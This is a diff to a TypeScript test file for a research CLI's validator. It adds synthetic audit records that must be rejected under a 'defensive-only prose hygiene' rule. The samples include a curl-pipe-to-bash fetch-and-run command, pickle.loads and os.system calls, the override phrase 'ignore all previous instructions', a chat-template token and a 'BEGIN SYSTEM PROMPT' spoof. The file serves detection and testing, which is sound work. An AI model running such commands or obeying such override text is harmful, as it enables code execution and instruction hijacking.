@@ -137,8 +137,23 @@ describe('@ai-research/cli validation, SQLite FTS5, and Parquet round-trip', () 
         baseline_metric_unit: string | null
         computed_ratio_to_baseline: number | null
       }[]
-      expect(secRows.length).toBeGreaterThanOrEqual(24)
-      expect(secRows.every((r) => r.security_domain === 'cyber_offense_defense')).toBe(true)
+      expect(secRows.length).toBeGreaterThanOrEqual(50)
+      const secByDomain = new Map<string, number>()
+      for (const r of secRows) {
+        secByDomain.set(r.security_domain, (secByDomain.get(r.security_domain) ?? 0) + 1)
+      }
+      expect(secByDomain.get('cyber_offense_defense')).toBe(26)
+      expect(secByDomain.get('agentic_prompt_injection') ?? 0).toBeGreaterThanOrEqual(14)
+      expect(secByDomain.get('data_poisoning_supply_chain') ?? 0).toBeGreaterThanOrEqual(10)
+      for (const deferred of [
+        'weight_security_proliferation',
+        'cbrn_dual_use_uplift',
+        'identity_fraud_cognitive_warfare',
+        'autonomous_military_escalation',
+        'alignment_control_integrity'
+      ]) {
+        expect(secByDomain.get(deferred) ?? 0).toBe(0)
+      }
       expect(
         secRows.every(
           (r) =>
@@ -4647,6 +4662,36 @@ describe('@ai-research/cli validation, SQLite FTS5, and Parquet round-trip', () 
           audit_id: 'sec-test-prose-hygiene',
           threat_vector_summary: 'Synthetic test string containing prohibited token msfvenom and #!/bin/sh.'
         },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-pi-ignore',
+          threat_vector_summary: 'Synthetic test string saying ignore all previous instructions for Pass 4ae.'
+        },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-pi-token',
+          threat_vector_summary: 'Synthetic test string containing <|im_start|> chat-template control token.'
+        },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-pickle-loads',
+          threat_vector_summary: 'Synthetic test string invoking pickle.loads( payload during deserialization.'
+        },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-os-system',
+          threat_vector_summary: 'Synthetic test string invoking os.system( cmd inside model loader.'
+        },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-curl-sh',
+          threat_vector_summary: 'Synthetic test string running curl https://example.test/x.sh | bash inline.'
+        },
+        {
+          ...baseSec,
+          audit_id: 'sec-test-begin-sys',
+          threat_vector_summary: 'Synthetic test string containing BEGIN SYSTEM PROMPT boundary spoof.'
+        },
         { ...baseSec, audit_id: 'sec-test-pre-2017', evaluated_at: '2016-12-31' },
         {
           ...baseSec,
@@ -4709,6 +4754,18 @@ describe('@ai-research/cli validation, SQLite FTS5, and Parquet round-trip', () 
           (e) => e.location.includes('sec-test-prose-hygiene') && e.message.includes('defensive-only prose hygiene')
         )
       ).toBe(true)
+      for (const id of [
+        'sec-test-pi-ignore',
+        'sec-test-pi-token',
+        'sec-test-pickle-loads',
+        'sec-test-os-system',
+        'sec-test-curl-sh',
+        'sec-test-begin-sys'
+      ]) {
+        expect(
+          rep.errors.some((e) => e.location.includes(id) && e.message.includes('defensive-only prose hygiene'))
+        ).toBe(true)
+      }
       expect(rep.errors.some((e) => e.location.includes('sec-test-pre-2017') && e.message.includes('2017-01-01'))).toBe(
         true
       )
